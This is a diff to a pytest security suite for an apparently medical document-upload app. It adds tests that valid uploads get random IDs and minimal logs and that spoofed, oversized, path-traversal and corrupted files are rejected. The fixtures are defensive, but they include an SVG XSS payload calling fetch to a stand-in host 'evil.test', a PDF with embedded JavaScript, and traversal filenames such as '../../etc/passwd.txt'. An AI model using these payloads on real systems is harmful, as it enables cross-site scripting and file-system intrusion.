@@ -3,6 +3,7 @@
 from __future__ import annotations
 
 import io
+import logging
 import re
 import time
 import tomllib
@@ -39,7 +40,10 @@ from core.gemini_client import (
 )
 from core.handoff import build_compact_handoff_payload, format_handoff_markdown
 from core.ingestion import (
+    MAX_SESSION_UPLOAD_BYTES,
     MAX_UPLOAD_BYTES,
+    UploadValidationError,
+    ephemeral_secure_temp_file,
     ingest_text_note,
     ingest_uploaded_file,
     load_demo_patients,
@@ -193,12 +197,14 @@ def test_sec_03_image_exif_stripped_and_active_pdf_rejected() -> None:
     raw_with_exif = buf.getvalue()
     assert b"GPS_Phone_Tracker_Secret_Model" in raw_with_exif
 
-    doc = ingest_uploaded_file("rx_photo.jpg", raw_with_exif)
+    doc = ingest_uploaded_file("rx_photo.jpg", raw_with_exif, declared_mime="image/jpeg")
     assert doc.modality == "image"
+    assert doc.internal_file_id.startswith("doc_")
+    assert "rx_photo" not in doc.filename
     assert b"GPS_Phone_Tracker_Secret_Model" not in doc.raw_bytes
 
-    with pytest.raises(ValueError, match="disallowed active"):
-        ingest_uploaded_file("bad.pdf", b"%PDF-1.4\n1 0 obj << /JavaScript (x) >> endobj")
+    with pytest.raises(UploadValidationError, match="scripts, embedded files, or automatic actions"):
+        ingest_uploaded_file("bad.pdf", b"%PDF-1.4\n1 0 obj << /JavaScript (x) >> endobj\n%%EOF")
 
 
 # 4. File type, size, magic-byte & filename validation
@@ -207,16 +213,16 @@ def test_sec_04_upload_size_magic_bytes_and_filename_sanitized() -> None:
     assert ".." not in san1 and "/" not in san1 and "[" not in san1 and san1.endswith(".pdf")
     assert sanitize_filename("..\\..\\secret_note.txt") == "secret_note.txt"
 
-    with pytest.raises(ValueError, match="5 MB"):
+    with pytest.raises(UploadValidationError, match="10 MB"):
         ingest_uploaded_file("huge.txt", b"A" * (MAX_UPLOAD_BYTES + 1))
 
-    with pytest.raises(ValueError, match="does not match"):
+    with pytest.raises(UploadValidationError, match="Executable files"):
         ingest_uploaded_file("disguised.png", b"MZ\x90\x00not_a_png")
 
-    with pytest.raises(ValueError, match="valid %PDF-"):
-        ingest_uploaded_file("fake.pdf", b"<html>not a pdf</html>")
+    with pytest.raises(UploadValidationError, match="valid PDF"):
+        ingest_uploaded_file("fake.pdf", b"This is not a pdf header")
 
-    with pytest.raises(ValueError, match="null bytes"):
+    with pytest.raises(UploadValidationError, match="unreadable binary data"):
         ingest_uploaded_file("bin.txt", b"hello\x00world")
 
 
@@ -451,7 +457,7 @@ def test_sec_12_13_dependencies_and_streamlit_config_hardened() -> None:
     assert "cryptography>=" in reqs and "pillow>=12.3.0" in reqs
 
     cfg = tomllib.loads((ROOT / ".streamlit" / "config.toml").read_text(encoding="utf-8"))
-    assert cfg["server"]["maxUploadSize"] == 5
+    assert cfg["server"]["maxUploadSize"] == 10
     assert cfg["server"]["enableXsrfProtection"] is True
     assert cfg["server"]["enableCORS"] is True
     assert cfg["server"]["enableStaticServing"] is False
@@ -733,3 +739,108 @@ def test_sec_20_ui_disclaimer_and_prompt_injection_handling() -> None:
     form_submits[0].click().run()
     assert not at.exception
     assert any("Document blocked by security guardrail" in (e.title or "") or "security guardrail" in e.value.lower() for e in at.error)
+
+
+# 21. Comprehensive OWASP upload hardening tests (11 required scenarios + temp cleanup + minimal logging)
+def _sample_img_bytes(fmt: str) -> bytes:
+    buf = io.BytesIO()
+    Image.new("RGB", (12, 12), color=(15, 107, 117)).save(buf, format=fmt)
+    return buf.getvalue()
+
+
+def test_sec_21_owasp_valid_uploads_random_ids_and_minimal_logging(caplog: pytest.LogCaptureFixture) -> None:
+    caplog.set_level(logging.INFO, logger="careloop.uploads")
+    valid_jpg = _sample_img_bytes("JPEG")
+    valid_png = _sample_img_bytes("PNG")
+    valid_pdf = b"%PDF-1.4\n1 0 obj << /Type /Catalog >> endobj\ntrailer <<>>\n%%EOF"
+    valid_txt = b"DISCHARGE SUMMARY\nTab Metformin 500 mg OD after breakfast"
+
+    doc_jpg = ingest_uploaded_file("Patient_Ramesh_Scan.jpg", valid_jpg, declared_mime="image/jpeg")
+    doc_png = ingest_uploaded_file("rx_scan.png", valid_png, declared_mime="image/png")
+    doc_pdf = ingest_uploaded_file("discharge_note.pdf", valid_pdf, declared_mime="application/pdf")
+    doc_txt = ingest_uploaded_file("clinic_instructions.txt", valid_txt, declared_mime="text/plain")
+
+    assert doc_jpg.modality == "image" and doc_jpg.mime_type == "image/jpeg"
+    assert doc_png.modality == "image" and doc_png.mime_type == "image/png"
+    assert doc_pdf.modality == "pdf" and doc_pdf.mime_type == "application/pdf"
+    assert doc_txt.modality == "text" and doc_txt.mime_type == "text/plain"
+
+    # Random internal file identifiers generated; original user filenames never leaked or reused
+    for orig, d in [
+        ("Patient_Ramesh_Scan", doc_jpg),
+        ("rx_scan", doc_png),
+        ("discharge_note", doc_pdf),
+        ("clinic_instructions", doc_txt),
+    ]:
+        assert d.internal_file_id.startswith("doc_") and len(d.internal_file_id) >= 20
+        assert orig not in d.filename
+        assert d.filename.startswith(d.internal_file_id)
+
+    # Logs record only minimal metadata (file type, size, outcome), never contents or original names
+    joined_logs = "\n".join(rec.getMessage() for rec in caplog.records)
+    assert "Patient_Ramesh_Scan" not in joined_logs
+    assert "Metformin" not in joined_logs
+    assert "outcome=accepted" in joined_logs
+    assert "size_bytes=" in joined_logs
+
+
+def test_sec_22_owasp_rejected_upload_scenarios() -> None:
+    valid_jpg = _sample_img_bytes("JPEG")
+    valid_txt = b"Tab Metformin 500 mg OD"
+
+    # Invalid extension (.exe, .webp, .docm, .zip, .html, .sh)
+    for bad_name in ("payload.exe", "photo.webp", "macro.docm", "archive.zip", "page.html", "script.sh", "note.pdf.exe"):
+        with pytest.raises(UploadValidationError, match="supported|blocked"):
+            ingest_uploaded_file(bad_name, valid_txt)
+
+    # Spoofed extension / MIME / magic mismatch
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("fake_jpg.jpg", b"<html><script>alert(1)</script></html>", declared_mime="image/jpeg")
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("spoof_png.png", valid_jpg, declared_mime="image/png")
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("spoof_mime.txt", valid_txt, declared_mime="application/pdf")
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("macro_zip.txt", b"PK\x03\x04malicious_office_archive", declared_mime="text/plain")
+
+    # Oversized file (> 10 MB) & session quota (> 30 MB)
+    with pytest.raises(UploadValidationError, match="10 MB"):
+        ingest_uploaded_file("too_big.txt", b"A" * (MAX_UPLOAD_BYTES + 1))
+    with pytest.raises(UploadValidationError, match="30 MB"):
+        ingest_uploaded_file("over_quota.txt", valid_txt, session_uploaded_bytes=MAX_SESSION_UPLOAD_BYTES)
+
+    # Empty / zero-byte & whitespace-only files
+    with pytest.raises(UploadValidationError, match="empty"):
+        ingest_uploaded_file("empty.pdf", b"")
+    with pytest.raises(UploadValidationError, match="empty"):
+        ingest_uploaded_file("blank.txt", b"   \r\n\t  ")
+
+    # Path-traversal & null-byte filenames
+    for trav_name in ("../../etc/passwd.txt", "..\\..\\secret.pdf", "subdir/rx.jpg", "C:\\Windows\\win.txt", "rx.jpg\x00.txt"):
+        with pytest.raises(UploadValidationError, match="unsafe characters|folder paths|blocked"):
+            ingest_uploaded_file(trav_name, valid_jpg)
+
+    # Malicious SVG (both direct .svg extension and renamed .txt / .png)
+    svg_payload = b'<svg xmlns="http://www.w3.org/2000/svg" onload="alert(1)"><script>fetch("https://evil.test")</script></svg>'
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("xss.svg", svg_payload, declared_mime="image/svg+xml")
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("xss_renamed.txt", svg_payload, declared_mime="text/plain")
+    with pytest.raises(UploadValidationError):
+        ingest_uploaded_file("xss_renamed.png", svg_payload, declared_mime="image/png")
+
+    # Corrupted / truncated PDF
+    with pytest.raises(UploadValidationError, match="damaged or incomplete"):
+        ingest_uploaded_file("corrupt_no_eof.pdf", b"%PDF-1.4\n1 0 obj << /truncated")
+    with pytest.raises(UploadValidationError, match="invalid or mismatched|valid PDF"):
+        ingest_uploaded_file("corrupt_version.pdf", b"%PDF-9.9\ngarbage")
+
+
+def test_sec_23_ephemeral_temp_cleanup_and_no_permanent_disk_files() -> None:
+    held_path: Path | None = None
+    with ephemeral_secure_temp_file(b"Temp medical text", "doc_testtoken123", ".txt") as tmp_path:
+        held_path = tmp_path
+        assert tmp_path.exists() and not tmp_path.is_symlink()
+        assert tmp_path.name == "doc_testtoken123.txt"
+    assert held_path is not None and not held_path.exists()
+    assert not held_path.parent.exists()
